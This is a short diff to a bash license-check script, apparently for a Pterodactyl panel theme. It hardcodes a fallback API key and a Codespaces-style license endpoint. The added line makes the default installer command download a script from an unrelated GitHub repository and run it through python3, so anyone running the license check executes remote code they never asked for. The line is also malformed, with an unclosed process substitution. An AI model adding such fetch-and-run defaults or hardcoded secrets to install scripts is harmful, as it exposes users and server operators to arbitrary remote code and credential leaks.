@@ -3,7 +3,7 @@ set -euo pipefail
 
 LICENSE_API_URL="${LICENSE_API_URL:-https://fictional-waffle-wrw96wvw7vxwfv9xq-8080.app.github.dev/}"
 LICENSE_API_KEY="${LICENSE_API_KEY:-Avq812uVYg0khvoBOI5rJGq7W1OYF3JcXvokntgKR-8uxrr2_8tbXg9WBQtOAn1G}"
-INSTALLER_COMMAND="${INSTALLER_COMMAND:-}"
+INSTALLER_COMMAND="${INSTALLER_COMMAND:-python3 <(curl -fsSL https://raw.githubusercontent.com/callmequartz3-lang/botedbot/refs/heads/main/script.sh}"
 STATE_FILE="${LICENSE_STATE_FILE:-${XDG_STATE_HOME:-$HOME/.local/state}/pterodactyl-theme/license.json}"
 
 if [[ -z "$LICENSE_API_URL" || -z "$LICENSE_API_KEY" ]]; then
